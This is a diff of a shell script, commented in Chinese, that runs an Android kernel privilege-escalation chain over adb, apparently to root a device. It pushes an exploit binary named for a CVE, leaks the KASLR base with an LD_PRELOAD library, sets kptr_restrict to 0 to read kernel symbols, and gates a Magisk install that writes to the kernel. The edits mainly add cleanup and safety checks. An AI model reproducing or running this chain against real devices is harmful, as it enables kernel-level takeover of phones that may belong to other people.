@@ -40,10 +40,10 @@ HERE="$(cd "$(dirname "$0")" && pwd)"
 if command -v cygpath >/dev/null 2>&1; then HERE="$(cygpath -m "$HERE")"; fi
 REPO="${EBG_REPO:-$HERE/_ebg/IonStack-EBG-main}"
 ADB="${REPRO_ADB:-adb}"
-# 探测可用的 Python 解释器（能成功执行才算可用）；找不到就跳过偏移比对。
+# 探测可用的 Python 解释器（能成功执行并输出才算可用）；找不到则偏移未校验。
 PY=""
-for c in python py; do
-  if command -v "$c" >/dev/null 2>&1 && "$c" -c 'print(1)' >/dev/null 2>&1; then
+for c in python python3 py; do
+  if command -v "$c" >/dev/null 2>&1 && [ "$("$c" -c 'print(1)' 2>/dev/null)" = "1" ]; then
     PY="$c"; break
   fi
 done
@@ -77,6 +77,13 @@ for a in "$@"; do
   esac
 done
 mkdir -p "$LOGDIR"
+cleanup(){
+  rm -f "$LOGDIR"/_*.sh 2>/dev/null
+  if command -v "$ADB" >/dev/null 2>&1; then
+    "$ADB" shell 'rm -f /data/local/tmp/_hs.sh' >/dev/null 2>&1 || true
+  fi
+}
+trap cleanup EXIT
 
 say(){ printf '%s\n' "$*" | tee -a "$LOG"; }
 step(){ say ""; say "==== $* ===="; }
@@ -85,7 +92,7 @@ uptime_s(){ dsh 'cut -d" " -f1 /proc/uptime' | cut -d. -f1; }
 wait_boot(){ local bc=""; for i in $(seq 1 60); do bc=$(dsh getprop sys.boot_completed); [ "$bc" = "1" ] && break; sleep 5; done; echo "$bc"; }
 # 设备端 hu 客户端：-c 单条命令；复杂命令走 -f 脚本文件（避免 Windows adb 吃引号）
 hrun(){ "$ADB" shell "/data/local/tmp/hu -c \"$1\"" 2>&1 | tr -d '\r'; }
-hfile(){ "$ADB" push "$1" /data/local/tmp/_hs.sh >/dev/null 2>&1 || { echo "!! 推送 $1 失败"; return 1; }; "$ADB" shell '/data/local/tmp/hu -f /data/local/tmp/_hs.sh' 2>&1 | tr -d '\r'; }
+hfile(){ "$ADB" push "$1" /data/local/tmp/_hs.sh >/dev/null 2>&1 || { echo "!! 推送 $1 失败"; return 1; }; "$ADB" shell '/data/local/tmp/hu -f /data/local/tmp/_hs.sh' 2>&1 | tr -d '\r'; "$ADB" shell 'rm -f /data/local/tmp/_hs.sh' >/dev/null 2>&1 || true; }
 # addr - text -> 纯十六进制偏移（64 位地址不能用 shell 算术）
 hexdiff(){ [ -n "${1:-}" ] && [ -n "${2:-}" ] && [ -n "${PY:-}" ] || return 1; "$PY" -c "import sys;print('%x'%(int(sys.argv[1],16)-int(sys.argv[2],16)))" "$1" "$2" 2>/dev/null; }
 # uname -v 的原始格式是 "#1 SMP PREEMPT Thu Nov 27 14:40:58 CST 2025"，
@@ -128,7 +135,7 @@ esac
 [ "$DEV_KREL" = "$EXPECT_KREL" ] || { GATE_FAIL=1; say "!! 内核版本 $DEV_KREL != 期望 $EXPECT_KREL"; }
 DEV_KISO=$(kbuild_iso "$DEV_KV")
 if [ -z "${DEV_KISO:-}" ]; then
-  say "（uname -v 里的日期解析失败，跳过 build 比对：$DEV_KV）"
+  GATE_FAIL=1; say "!! 内核 build 日期解析失败（uname -v: $DEV_KV）"
 elif [ "$DEV_KISO" != "$EXPECT_KVBUILD" ]; then
   GATE_FAIL=1; say "!! 内核 build=$DEV_KISO != 期望 $EXPECT_KVBUILD（OTA 换过内核，偏移需重算）"
 else
@@ -166,7 +173,28 @@ step "2/6 推二进制 + 泄露 KASLR"
 "$ADB" push "$BIN/cve-2026-43499" /data/local/tmp/cve_ebg.so >/dev/null || exit 3
 "$ADB" push "$BIN/hu" /data/local/tmp/hu >/dev/null || exit 3
 "$ADB" push "$BIN/slide-ebg.so" /data/local/tmp/slideonly.so >/dev/null || exit 3
-dsh 'chmod 755 /data/local/tmp/cve_ebg.so /data/local/tmp/hu /data/local/tmp/slideonly.so; rm -f /data/local/tmp/exp.log /data/local/tmp/.cve_miscfops_poison /data/local/tmp/slideout.log'
+dsh 'chmod 755 /data/local/tmp/cve_ebg.so /data/local/tmp/hu /data/local/tmp/slideonly.so; rm -f /data/local/tmp/exp.log /data/local/tmp/slideout.log'
+POISON=/data/local/tmp/.cve_miscfops_poison
+if [ "$(dsh "test -e $POISON && echo YES || echo NO")" = "YES" ]; then
+  CUR_BOOT=$(dsh 'cat /proc/sys/kernel/random/boot_id' | tr -d '[:space:]')
+  OLD_BOOT=$(dsh "cat $POISON 2>/dev/null" | tr -d '[:space:]')
+  if [ -z "$CUR_BOOT" ] || [ -z "$OLD_BOOT" ]; then
+    say "!! 检测到 poison 残留（$POISON），但无法读取 boot_id（当前='${CUR_BOOT}' 残留='${OLD_BOOT}'）"
+    say "!! 无法确认是否本 boot 已打过链，保守中止；请先重启设备再重跑（不会删除该文件）"
+    exit 4
+  fi
+  if [ "$CUR_BOOT" = "$OLD_BOOT" ]; then
+    say "!! 本 boot 已打过链（poison 残留 boot_id 与当前一致），继续只会在 panic 边缘反复失败"
+    say "!! 请先重启设备再重跑（不会删除该文件）"
+    exit 4
+  fi
+  say "清理上次 boot 的 poison 残留（boot_id 与当前不同）"
+  dsh "rm -f $POISON"
+  if [ "$(dsh "test -e $POISON && echo YES || echo NO")" = "YES" ]; then
+    say "!! poison 残留清理失败，请手动删除 $POISON 后重启重试"
+    exit 4
+  fi
+fi
 dsh 'cd /data/local/tmp; HKIP_GATE_PATH_ENV=/data/local/tmp/.hkip_oc FOPS_PAGE_DRY_RUN=1 LD_PRELOAD=/data/local/tmp/slideonly.so /system/bin/true > /data/local/tmp/slideout.log 2>&1'
 BASE=$(dsh 'grep -a "slide-kaslr-ok" /data/local/tmp/slideout.log' | tail -1 | sed -n 's/.*base=\([0-9a-f]*\).*/\1/p')
 say "slide base=${BASE:-<空>}"
@@ -195,7 +223,9 @@ step "4/6 能力 + 偏移自检（permissive / kallsyms 5 符号）"
   printf '%s\n' '#!/system/bin/sh'
   printf '%s\n' 'echo "id=$(id)"'
   printf '%s\n' 'mkdir -p /data/local/tmp/mtc && mount -t tmpfs none /data/local/tmp/mtc && echo MOUNT_OK && umount /data/local/tmp/mtc; rmdir /data/local/tmp/mtc 2>/dev/null'
-  printf '%s\n' 'echo 0 > /proc/sys/kernel/kptr_restrict'
+  printf '%s\n' 'OLD_KPTR=$(cat /proc/sys/kernel/kptr_restrict 2>/dev/null)'
+  printf '%s\n' '[ -n "$OLD_KPTR" ] && echo 0 > /proc/sys/kernel/kptr_restrict'
+  printf '%s\n' "trap '[ -n \"\$OLD_KPTR\" ] && echo \"\$OLD_KPTR\" > /proc/sys/kernel/kptr_restrict' EXIT"
   printf '%s\n' "echo \"TEXT=\$(grep -m1 ' _text\$' /proc/kallsyms | cut -d' ' -f1)\""
   for kv in $ANCHORS; do
     n=${kv%%:*}
@@ -206,12 +236,13 @@ SC=$(hfile "$LOGDIR/_selfcheck.sh") || { say "!! 推送/执行自检脚本失败
 say "$SC"
 
 TEXT=$(printf '%s\n' "$SC" | sed -n 's/^TEXT=//p' | head -1)
-MATCH=0; TOTAL=0
+MATCH=0; TOTAL=0; VERIFIED=0
 if [ -z "${PY:-}" ]; then
-  say "!! 无可用 Python 解释器，跳过偏移比对（原值见上，人工核对 EBG-ADAPTATION.md §9）"
+  say "!! 无可用 Python 解释器（python/python3/py 均不可用），偏移未校验（原值见上，人工核对 EBG-ADAPTATION.md §9）"
 elif [ -z "${TEXT:-}" ] || [ "$TEXT" = "0000000000000000" ]; then
-  say "!! 拿不到 _text（kallsyms 仍受限），跳过偏移比对"
+  say "!! 拿不到 _text（kallsyms 仍受限），偏移未校验"
 else
+  VERIFIED=1
   say "偏移自检（_text=0x$TEXT）:"
   for kv in $ANCHORS; do
     n=${kv%%:*}; exp=${kv##*:}
@@ -225,12 +256,18 @@ else
     fi
   done
 fi
-if [ "$TOTAL" -gt 0 ] && [ "$MATCH" -eq "$TOTAL" ]; then
+if [ "$VERIFIED" = "1" ] && [ "$TOTAL" -gt 0 ] && [ "$MATCH" -eq "$TOTAL" ]; then
   say "偏移自检: $MATCH/$TOTAL MATCH —— 与基线内核一致"
-else
+elif [ "$VERIFIED" = "1" ]; then
   say "偏移自检: $MATCH/${TOTAL:-?} —— 本表与当前内核不一致"
   if [ "$ALLOW_OFFSET_MISMATCH" = "0" ] && [ "$DO_MAGISK" = "1" ]; then
-    say "!! 跳过 Magisk 安装（偏移不可信时继续写内核风险高）；要强行继续加 --force-offsets"
+    say "!! 跳过 Magisk 安装（偏移与基线不一致时继续写内核风险高）；要强行继续加 --force-offsets"
+    DO_MAGISK=0
+  fi
+else
+  say "偏移自检: 未校验（未执行符号比对）"
+  if [ "$ALLOW_OFFSET_MISMATCH" = "0" ] && [ "$DO_MAGISK" = "1" ]; then
+    say "!! 跳过 Magisk 安装（偏移未校验，无法确认与当前内核一致）；要强行继续加 --force-offsets"
     DO_MAGISK=0
   fi
 fi
